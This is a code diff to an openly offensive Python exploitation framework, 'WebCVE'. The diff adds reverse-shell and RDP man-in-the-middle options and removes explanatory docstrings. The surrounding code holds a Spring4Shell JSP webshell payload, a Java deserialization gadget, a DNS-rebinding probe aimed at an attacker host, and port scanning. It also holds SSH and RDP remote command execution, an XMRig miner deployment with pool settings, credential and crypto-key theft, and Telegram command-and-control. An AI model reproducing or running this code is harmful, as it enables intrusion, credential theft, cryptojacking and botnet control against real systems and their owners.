@@ -1,13 +1,14 @@
 # ========================= cve_module.py ==========================
 # Project: WebCVE - Offensive Web Application Exploitation Engine
-# Version: 1.1.0 | GitHub: yourusername/webcve
+# Version: 1.2.0 | GitHub: yourusername/webcve
 # License: MIT
 # Description: Aggressive, real-world web application CVE exploitation engine.
 # Handles RCE, browser session exploitation, credential theft, crypto key
 # exfiltration, lateral movement, botnet deployment, low-CPU crypto miner,
 # Telegram C2, Playwright evidence capture, remote-screen VNC access,
 # Java RCE (Spring4Shell / Java4Shell / deserialization), SSH control,
-# RDP control, fast DNS-resolved port scanner, and DNS-rebinding probes.
+# RDP control, fast DNS-resolved port scanner, DNS-rebinding probes,
+# reverse shell listener, and RDP MITM interceptor.
 
 TELEGRAM_BOT_TOKEN = "YOUR_TELEGRAM_BOT_TOKEN_HERE"
 TELEGRAM_USERNAME  = "YOUR_TELEGRAM_USERNAME_HERE"
@@ -69,6 +70,18 @@ try:
     from telegram_ratelimit import TelegramRateLimiter
 except ImportError:
     TelegramRateLimiter = None
+
+try:
+    from shells import (
+        ReverseShellListener,
+        spawn_reverse_shell,
+        run_reverse_shell_workflow,
+        RDPInterceptor,
+        rdp_to_reverse_shell,
+    )
+except ImportError:
+    ReverseShellListener = spawn_reverse_shell = None
+    run_reverse_shell_workflow = RDPInterceptor = rdp_to_reverse_shell = None
 
 logging.basicConfig(
     level=logging.INFO,
@@ -546,11 +559,7 @@ class CouchBaseExploiter(CVEExploiter):
 
 # ========================= CATEGORY 23: JAVA DEEP =========================
 class Spring4ShellExploiter(CVEExploiter):
-    """CVE-2022-22965 — Spring Framework RCE via classloader data binding.
-
-    Prerequisites: Spring < 5.3.18 / < 5.2.20, Java 9+, Tomcat WAR deployment.
-    Writes a JSP webshell via Tomcat's AccessLogValve, then verifies it with `id`.
-    """
+    """CVE-2022-22965 — Spring Framework RCE via classloader data binding."""
     def run(self) -> Dict:
         payload = (
             '<% if ("cmd".equals(request.getParameter("cmd"))) {'
@@ -577,12 +586,7 @@ class Spring4ShellExploiter(CVEExploiter):
 
 
 class Java4ShellExploiter(CVEExploiter):
-    """CVE-2026-114938 — Java4Shell heap overflow in AVX-512 Base64 decoder.
-
-    Affects OpenJDK 17.0.6–17.0.21, 21.x, 25.x, 27.x on x86-64 with AVX-512 VBMI.
-    Detection is probabilistic (crash / connection reset after crafted input),
-    not signature-based.
-    """
+    """CVE-2026-114938 — Java4Shell heap overflow in AVX-512 Base64 decoder."""
     def run(self) -> Dict:
         trigger = b"AAAA" * 64 + b"=="
         st = self._http("/", data=trigger, method="POST",
@@ -597,11 +601,7 @@ class Java4ShellExploiter(CVEExploiter):
 
 
 class JavaDeserializationExploiter(CVEExploiter):
-    """Generic Java deserialization probe — URLDNS gadget (no RCE, confirms sink).
-
-    A crafted serialized HashMap with a URL key triggers a DNS lookup to an
-    attacker-controlled host when deserialized. Watch DNS logs for the callback.
-    """
+    """Generic Java deserialization probe — URLDNS gadget (no RCE, confirms sink)."""
     def run(self) -> Dict:
         urldns_b64 = (
             "rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFxUAAwACTAAF"
@@ -650,7 +650,6 @@ EXPLOIT_REGISTRY = [
 
 
 # ========================= SCANNER =========================
-# Fast TCP port scanner with DNS resolution and optional banner grab.
 COMMON_PORTS = [
     20, 21, 22, 23, 25, 53, 67, 68, 69, 80, 88, 110, 111, 119, 123,
     135, 137, 138, 139, 143, 161, 389, 443, 445, 465, 514, 515, 587,
@@ -705,7 +704,6 @@ def _banner(ip: str, port: int, timeout: float = 1.0) -> Optional[str]:
 
 def scan_host(host: str, ports: List[int] = None, timeout: float = 0.3,
               max_workers: int = 500, grab_banners: bool = False) -> Dict:
-    """Scan a single host (DNS-resolved once). Returns sorted open ports + services."""
     ports = list(ports or COMMON_PORTS)
     resolved = resolve_host(host)
     if not resolved["ip"]:
@@ -737,7 +735,6 @@ def scan_host(host: str, ports: List[int] = None, timeout: float = 0.3,
 
 def scan_range(base: str, ports: List[int] = None, timeout: float = 0.3,
                max_workers: int = 1000) -> List[Dict]:
-    """Sweep .1-.254 of a /24 (e.g. '192.168.1' or '192.168.1.0/24')."""
     net = base.split("/")[0].rsplit(".", 1)[0] if "/" in base else base
     hosts = [f"{net}.{i}" for i in range(1, 255)]
     results = []
@@ -763,7 +760,6 @@ def _ssh_connect(host, port, user, password, key_path, timeout):
 
 def ssh_exec(host: str, command: str, user: str = "root", password: str = "",
              port: int = 22, key_path: str = None, timeout: float = 15.0) -> Dict:
-    """Run a command over SSH. Returns stdout/stderr/exit_status."""
     if paramiko is None:
         return {"executed": False, "error": "paramiko not installed"}
     result = {"host": host, "command": command, "executed": False,
@@ -787,7 +783,6 @@ def ssh_exec(host: str, command: str, user: str = "root", password: str = "",
 def ssh_upload(host: str, local_path: str, remote_path: str,
                user: str = "root", password: str = "", port: int = 22,
                key_path: str = None, timeout: float = 15.0) -> Dict:
-    """Upload a file over SFTP."""
     if paramiko is None:
         return {"uploaded": False, "error": "paramiko not installed"}
     result = {"host": host, "local": local_path, "remote": remote_path,
@@ -809,7 +804,6 @@ def ssh_upload(host: str, local_path: str, remote_path: str,
 def ssh_tunnel(host: str, local_port: int, remote_host: str, remote_port: int,
                user: str = "root", password: str = "", port: int = 22,
                key_path: str = None, timeout: float = 15.0) -> Dict:
-    """Create an SSH local port forward: local_port → remote_host:remote_port."""
     if paramiko is None:
         return {"tunnel": False, "error": "paramiko not installed"}
     result = {"host": host, "local_port": local_port,
@@ -827,7 +821,6 @@ def ssh_tunnel(host: str, local_port: int, remote_host: str, remote_port: int,
 
 # ========================= RDP CONTROL =========================
 def rdp_probe(host: str, port: int = 3389, timeout: float = 5.0) -> Dict:
-    """Detect RDP reachability and whether NLA is required (stdlib only)."""
     result = {"host": host, "port": port, "rdp_reachable": False,
               "nla_required": None, "error": None}
     try:
@@ -859,7 +852,6 @@ def rdp_probe(host: str, port: int = 3389, timeout: float = 5.0) -> Dict:
 def rdp_control(host: str, user: str, password: str, port: int = 3389,
                 domain: str = "", command: str = "id",
                 timeout: float = 15.0) -> Dict:
-    """Authenticate over RDP and inject a command via Win+R (needs aardwolf)."""
     result = {"host": host, "port": port, "user": user,
               "authenticated": False, "error": None, "output": None}
     if not AARDWOLF:
@@ -898,13 +890,6 @@ def rdp_control(host: str, user: str, password: str, port: int = 3389,
 
 # ========================= DNS REBINDING PROBE =========================
 class DNSRebindProbe:
-    """Detect TOCTOU SSRF guards vulnerable to DNS rebinding.
-
-    A vulnerable target resolves the hostname once for validation (public IP)
-    and again at connect time (private IP). Detecting the flip requires an
-    attacker-controlled DNS server with TTL=0; we check whether the target
-    will follow the rebind host to a private/metadata service.
-    """
     def __init__(self, target_url, rebind_host='rebind.attacker.test',
                  public_ip='1.2.3.4', private_ip='127.0.0.1'):
         self.target_url = target_url
@@ -935,12 +920,8 @@ class DNSRebindProbe:
             return {'vulnerability': None, 'error': str(e), 'success': False}
 
 
-# ========================= POST-EXPLOITATION (FULL, REAL MINER) =========================
+# ========================= POST-EXPLOITATION =========================
 class PostExploitation:
-    """Credential theft, crypto key exfiltration, session hijacking,
-    lateral movement, real low-CPU SSH crypto-miner deployment, and
-    remote-screen VNC access."""
-
     MINER_BINARY_URL = "https://github.com/xmrig/xmrig/releases/download/v6.21.0/xmrig-6.21.0-linux-static-x64.tar.gz"
     MINER_POOL       = "pool.supportxmr.com:3333"
     MINER_WALLET     = "YOUR_XMR_WALLET_HERE"
@@ -1101,8 +1082,6 @@ class PostExploitation:
                             password: str = '', key_path: str = None,
                             vnc_port: int = 5900,
                             bridge_port: int = 6080) -> Dict:
-        """SSH in, start x11vnc + websockify so the remote desktop is viewable
-        in a browser at http://HOST:BRIDGE_PORT/vnc.html."""
         if paramiko is None:
             return {'action': 'remote_screen', 'started': False,
                     'error': 'paramiko not installed'}
@@ -1154,8 +1133,6 @@ class PostExploitation:
 
 # ========================= TELEGRAM C2 =========================
 class TelegramC2:
-    """Telegram bot command-and-control channel."""
-
     def __init__(self, token: str = TELEGRAM_BOT_TOKEN, user_id: str = TELEGRAM_USERID):
         self.token = token
         self.user_id = user_id
@@ -1183,7 +1160,6 @@ class TelegramC2:
             return []
 
     def send_photo(self, png_bytes: bytes, caption: str = "") -> Dict:
-        """Send a PNG screenshot to Telegram as a photo message."""
         if 'YOUR_' in self.token:
             log.warning("Telegram token not configured; skipping photo send.")
             return {'sent': False}
@@ -1224,10 +1200,8 @@ class TelegramC2:
             return {'sent': False, 'error': str(e)}
 
 
-# ========================= EVIDENCE CAPTURE (PLAYWRIGHT) =========================
+# ========================= EVIDENCE CAPTURE =========================
 class EvidenceCapture:
-    """Headless-browser evidence capture using Playwright."""
-
     def __init__(self, timeout_ms: int = 15000, user_agent: str = None):
         self.timeout_ms = int(timeout_ms)
         self.user_agent = user_agent or (
@@ -1281,7 +1255,6 @@ class EvidenceCapture:
 
 
 class _LimiterAdapter:
-    """Adapter so a TelegramRateLimiter can be passed wherever a TelegramC2 is expected."""
     def __init__(self, limiter, client):
         self.limiter = limiter
         self.client = client
@@ -1293,7 +1266,7 @@ class _LimiterAdapter:
         return self.limiter.send_message(self.client, text)
 
 
-# ========================= MAIN (CLI EXTENDED) =========================
+# ========================= MAIN =========================
 def main():
     parser = argparse.ArgumentParser(description='WebCVE exploitation engine')
     parser.add_argument('url', help='Target URL')
@@ -1363,6 +1336,21 @@ def main():
                         help="Probe TARGET_URL for DNS-rebinding SSRF")
     parser.add_argument("--rebind-host", default="rebind.attacker.test",
                         help="Attacker-controlled DNS name that flips public→private")
+
+    # --- reverse shell ---
+    parser.add_argument("--reverse-shell", metavar="KIND:LHOST:LPORT",
+                        help="Spawn a reverse shell after a confirmed RCE. "
+                             "KIND = php|java|generic. Starts a listener on LPORT.")
+    parser.add_argument("--shell-wait", type=float, default=60.0,
+                        help="Seconds to wait for the reverse shell callback")
+
+    # --- RDP MITM ---
+    parser.add_argument("--rdp-mitm", metavar="TARGET_HOST[:PORT]",
+                        help="Start an RDP man-in-the-middle proxy (requires pyrdp)")
+    parser.add_argument("--rdp-mitm-port", type=int, default=3389,
+                        help="Local port to listen on for the RDP MITM (default 3389)")
+    parser.add_argument("--rdp-mitm-out", default="./rdp_capture",
+                        help="Output directory for captured RDP hashes/sessions")
 
     args = parser.parse_args()
 
@@ -1531,6 +1519,50 @@ def main():
     if args.dns_rebind:
         result["dns_rebind"] = DNSRebindProbe(
             args.dns_rebind, rebind_host=args.rebind_host).run()
+
+    # --- reverse shell ---
+    if args.reverse_shell:
+        if run_reverse_shell_workflow is None:
+            parser.error("shells.py not found or missing run_reverse_shell_workflow — "
+                         "make sure shells.py is in the same directory as cve_module.py")
+        parts = args.reverse_shell.split(":")
+        if len(parts) != 3:
+            parser.error("--reverse-shell must be KIND:LHOST:LPORT (e.g. php:10.0.0.1:4444)")
+        kind, lhost, lport = parts[0], parts[1], int(parts[2])
+        target_url = args.url
+        shell_result = run_reverse_shell_workflow(
+            target_url, kind, lhost, lport, wait_timeout=args.shell_wait)
+        result["reverse_shell"] = {k: v for k, v in shell_result.items()
+                                    if k != "_listener"}
+        if shell_result.get("connected"):
+            log.info("Reverse shell connected — entering interactive mode")
+            shell_result["_listener"].interactive()
+            result["reverse_shell"]["interactive"] = True
+        else:
+            log.warning("Reverse shell did not connect within %.0fs",
+                        args.shell_wait)
+
+    # --- RDP MITM ---
+    if args.rdp_mitm:
+        if RDPInterceptor is None:
+            parser.error("shells.py not found or missing RDPInterceptor — "
+                         "make sure shells.py is in the same directory as cve_module.py")
+        host = args.rdp_mitm.split(":")[0]
+        port = int(args.rdp_mitm.split(":")[1]) if ":" in args.rdp_mitm else 3389
+        mitm = RDPInterceptor(listen_port=args.rdp_mitm_port,
+                              target_host=host, target_port=port,
+                              output_dir=args.rdp_mitm_out)
+        start = mitm.start()
+        result["rdp_mitm"] = start
+        if start.get("started"):
+            log.info("RDP MITM running — point victim RDP client at :%d",
+                     args.rdp_mitm_port)
+            log.info("Captured hashes will land in: %s", args.rdp_mitm_out)
+            try:
+                mitm.run_blocking()
+            except KeyboardInterrupt:
+                log.info("RDP MITM stopped by user")
+                mitm.stop()
 
     if args.telegram:
         if TelegramRateLimiter and CONFIG:
